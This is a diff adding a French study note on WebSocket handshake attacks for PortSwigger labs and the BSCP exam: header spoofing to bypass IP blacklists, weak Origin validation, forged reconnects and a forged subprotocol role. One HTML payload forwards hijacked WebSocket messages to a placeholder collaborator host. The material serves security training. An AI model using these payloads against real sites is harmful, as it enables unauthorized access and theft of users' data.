@@ -26,6 +26,81 @@ statut: en cours
 3. Pour cloner ou reconnecter, Burp affiche la requête de handshake complète : modifier les headers avant Connect.
 4. Cliquer Connect. Si le serveur répond `101 Switching Protocols`, la nouvelle connexion est utilisable dans le même onglet pour envoyer des messages.
 
+## Variantes et exploits
+
+Placeholders : `<LAB>` = `<lab-id>.web-security-academy.net`, `<IP>` = IP forgée (non-blacklist), `<ORIGIN>` = origine attaquante.
+
+### WS-H1 - Bypass IP allowlist via X-Forwarded-For
+Lab PortSwigger "Manipulating the WebSocket handshake". Le serveur consulte `X-Forwarded-For` pour décider d'accepter la connexion. Ajouter le header au handshake dans Repeater avant Connect.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| `X-Forwarded-For: <IP>` dans le handshake | reverse proxy ou app qui fait confiance au header | `101 Switching Protocols` au lieu de `401 blacklisted` | si l'infra valide la chaîne XFF ou utilise `True-Client-IP` à la place |
+
+```http
+// WS-H1 handshake avec X-Forwarded-For forgé
+GET /chat HTTP/1.1
+Host: <LAB>
+Sec-WebSocket-Version: 13
+Sec-WebSocket-Key: wDqumtseNBJdhkihL6PW7w==
+Connection: keep-alive, Upgrade
+Cookie: session=<SESSION>
+Upgrade: websocket
+X-Forwarded-For: 1.1.1.1
+```
+
+### WS-H2 - Validation Origin faible
+Le serveur devrait rejeter un `Origin` non autorisé mais accepte parfois `null`, un wildcard, ou n'en fait rien. Tester systématiquement.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| `Origin: null` (iframe sandboxed) | regex trop lax | handshake 101 depuis origine arbitraire | validation stricte avec allowlist exacte |
+| `Origin: https://evil.<LAB>` | validation par préfixe ou suffixe | handshake 101 | validation par egalité stricte |
+| suppression du header Origin | serveur ne tolère pas l'absence | 101 inattendu | serveur qui bloque l'absence |
+
+```http
+// WS-H2 origin null depuis iframe sandboxed
+Origin: null
+```
+
+```html
+<!-- WS-H2 pour générer Origin=null -->
+<iframe sandbox="allow-scripts" srcdoc='<script>
+  var ws = new WebSocket("wss://<LAB>/chat");
+  ws.onmessage = e => fetch("https://<COLLAB>", {method:"POST",body:e.data});
+</script>'></iframe>
+```
+
+### WS-H3 - Reconnexion avec handshake forgé dans Repeater
+Utile quand le handshake normal a passé un check qui ne se refait pas, ou quand un token embarqué a expiré. Dans Burp WebSocket Repeater, icône crayon > Reconnect.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| handshake cloné, headers modifiés avant Connect | besoin d'une nouvelle session WS dans le même contexte | onglet Repeater WS opérationnel avec la nouvelle connexion | si le serveur lie la connexion à l'état d'un cookie horodaté, cookie à rafraîchir aussi |
+
+```http
+// WS-H3 handshake reconnect avec token frais
+GET /chat?token=<TOKEN_FRAIS> HTTP/1.1
+Host: <LAB>
+Sec-WebSocket-Version: 13
+Sec-WebSocket-Key: wDqumtseNBJdhkihL6PW7w==
+Connection: keep-alive, Upgrade
+Cookie: session=<SESSION>
+Upgrade: websocket
+```
+
+### WS-H4 - Détournement via Sec-WebSocket-Protocol
+Certaines applis utilisent `Sec-WebSocket-Protocol` comme canal pour un sous-protocole ou un flag d'autorisation. Si la valeur est consommée comme un paramètre de session, elle peut être forgée.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| `Sec-WebSocket-Protocol: admin` | app lit le header pour un flag de rôle | connexion ouverte avec le rôle admin | header ignoré ou validé contre une liste blanche |
+
+```http
+// WS-H4 sous-protocole forgé
+Sec-WebSocket-Protocol: admin
+```
+
 ## Pièges BSCP
 - Les filtres XSS côté WebSocket sont souvent appliqués au contenu du message, pas au handshake. Bypasser par le handshake (ex : `X-Forwarded-For: 1.1.1.1` pour passer une IP blacklist) débloque l'accès, pas la XSS elle-même.
 - `Sec-WebSocket-Key` est aléatoire mais n'est **pas** une protection CSRF. Il sert uniquement à éviter les faux positifs de proxys cache. Ne pas confondre avec un jeton anti-CSRF.
@@ -54,3 +129,4 @@ To solve the lab, use a WebSocket message to trigger an `alert()` popup in the s
 - [[WebSockets]] (overview)
 - [[WebSockets-altering-messages]]
 - [[WebSockets-CSWSH]]
+- [[Payloads-cheatsheet]] : références `WS-H*`.
